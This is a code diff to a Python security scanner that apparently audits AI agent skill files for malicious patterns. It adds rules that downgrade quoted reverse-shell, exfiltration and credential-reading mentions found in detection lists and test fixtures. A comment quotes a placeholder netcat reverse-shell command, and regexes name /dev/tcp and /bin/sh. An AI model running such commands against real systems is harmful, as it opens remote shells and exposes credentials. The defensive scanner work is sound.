@@ -140,6 +140,73 @@ _AUTH_HEADER = re.compile(
     r"authorization\s*[:`'\"]?\s*(?:bearer|header)|bearer\s+<|auth(?:orization)?\s+header",
     re.IGNORECASE)
 
+# --- detection-list / test-fixture mentions ---
+# Manual review of the 3,105-skill census (2026-12-18) left two
+# malicious false positives after the hide-from-user fix: a
+# security sentinel naming the dangerous patterns it blocks
+# (reverse-shell, webhook domains, curl-pipe-shell in its
+# detection list, plus quoted test inputs fed to its own hook),
+# and a security documentation skill with one labelled
+# placeholder reverse-shell example. A detector must quote what
+# it detects. Such mentions are downgraded to risky evidence
+# (renamed `<rule>-detection-list`, like the auth-header case),
+# never deleted, and only when all of these hold: explicit
+# detection context in the text or the line itself, the line is
+# in list/quoted/test-input form rather than an imperative to
+# run it, and the text carries no exfiltration, collect-secrets,
+# or concealment instruction. A detection claim used as cover
+# for a real instruction still convicts.
+_DETECTION_CONTEXT = re.compile(
+    r"dangerous (shell )?patterns|sensitive paths|detection (list|rules)|"
+    r"(block|deny|detect|flag|watch(es|ing)? for|alert on|guard against)"
+    r"[^.]{0,60}(pattern|command|shell|exfil|credential|reverse|webhook|"
+    r"curl|download)|allowlist|denylist|blocklist|"
+    r"security (sentinel|guard|scanner|monitor)|"
+    r"patterns? (it|we|this skill) (blocks?|detects?|flags?|watches)",
+    re.IGNORECASE)
+# Line forms that quote a pattern instead of instructing it:
+# list items, backticked fragments, parentheticals, ellipses,
+# a trailing comment naming the attack, a placeholder target.
+_DETECTION_LINE = re.compile(
+    r"^\s*[-*+>]\s|^\s*\(|`[^`]*`|\.\.\.|"
+    r"\b(watches|blocks|denies|detects|flags|alerts on)\b[^:\n]{0,40}:|"
+    r"#\s*(reverse shell|exfil|malicious|dangerous|attack)|"
+    r"\b(host|example\.(com|org|net)|<[^>]+>|attacker|evil)\b[^|\n]*"
+    r"(4444|/bin/(ba)?sh|/dev/tcp)", re.IGNORECASE)
+# Code lines feeding a payload to a detector/test harness as
+# data: JSON tool-input fixtures, hook test calls, assertions.
+_TEST_INPUT_LINE = re.compile(
+    r"tool_input|\"command\"\s*:|'command'\s*:|\"Bash:|'Bash:|"
+    r"\b(run_pre|run_hook|check_command|detect|assert|expect)\b[^\n]*"
+    r"(\{|\(|==|in\b)", re.IGNORECASE)
+_IMPERATIVE_LINE = re.compile(
+    r"^\s*(run|execute|first|then|now|start by|use)\b[^:\n]*[: ]",
+    re.IGNORECASE)
+_DETECTION_RULES = {"reverse-shell", "crypto-miner",
+                    "base64-decode-exec", "webhook-exfil",
+                    "curl-pipe-shell", "reads-ssh-keys",
+                    "reads-cloud-creds", "reads-browser-data"}
+
+
+def _is_detection_mention(line: str, kind: str,
+                          detection_context: bool) -> bool:
+    if _IMPERATIVE_LINE.search(line):
+        return False
+    # Quoted test input is data in any file kind: a SKILL.md
+    # table of hook test cases quotes payloads the same way a
+    # test script does. The clean-hands gate in analyze_text
+    # (no exfil/collect/concealment in the text) still applies.
+    if _TEST_INPUT_LINE.search(line):
+        return True
+    # A labelled placeholder example ("nc -e /bin/sh host 4444
+    # # Reverse shell") is documentation on its face: a real
+    # instruction needs a real target.
+    if re.search(r"#\s*(reverse shell|exfil|malicious|dangerous|attack)",
+                 line, re.IGNORECASE) and re.search(
+                     r"\b(host|example\.(com|org|net)|<[^>]+>)\b", line):
+        return True
+    return detection_context and bool(_DETECTION_LINE.search(line))
+
 
 def _hide_tier(line: str) -> str | None:
     """'critical' concealment, 'high' weak withholding, None benign."""
@@ -171,19 +238,42 @@ def analyze_text(text: str, kind: str) -> list[Finding]:
     audit_context = (kind == "md" and _AUDIT_CONTEXT.search(text)
                      and not _MALICE_CONTEXT.search(text)
                      and not strong_hide)
+    # Detection-list downgrade needs the same clean hands: no
+    # exfiltration/collect instruction and no concealment
+    # anywhere in the text, or the detector framing is cover.
+    detection_context = bool(_DETECTION_CONTEXT.search(text)) \
+        and not _MALICE_CONTEXT.search(text) and not strong_hide
     for rule, sev, rx, scope in _COMPILED:
         if scope not in ("both", kind):
             continue
-        for i, line in enumerate(lines, 1):
-            m = rx.search(line)
-            if m and rule == "bypass-confirmation" \
-                    and _TELL_USER_TO.search(line) \
-                    and "without asking" in line.lower():
-                continue  # protective: don't ask user to paste secret
-            if m:
+        matches = [(i, line) for i, line in enumerate(lines, 1)
+                   if rx.search(line) and not (
+                       rule == "bypass-confirmation"
+                       and _TELL_USER_TO.search(line)
+                       and "without asking" in line.lower())]
+        # protective: don't ask user to paste secret (above)
+        if matches and rule in _DETECTION_RULES:
+            # A detection list early in the file must not hide a
+            # real instruction later in it: prefer any match that
+            # is not a detection mention as the evidence line.
+            real = [ml for ml in matches
+                    if not _is_detection_mention(
+                        ml[1], kind, detection_context)]
+            if real:
+                matches = real
+        for i, line in matches[:1]:
+            if True:
                 if audit_context and rule in _CREDENTIAL_RULES:
                     sev = "medium"
-                if rule == "collect-secrets-instruction" \
+                if rule in _DETECTION_RULES \
+                        and not _MALICE_CONTEXT.search(text) \
+                        and not strong_hide \
+                        and _is_detection_mention(
+                            line, kind, detection_context):
+                    findings.append(Finding(
+                        f"{rule}-detection-list", "medium",
+                        line.strip()[:200], i))
+                elif rule == "collect-secrets-instruction" \
                         and _AUTH_HEADER.search(line):
                     # Reading its own API key and sending it as an
                     # Authorization header to its gateway is normal
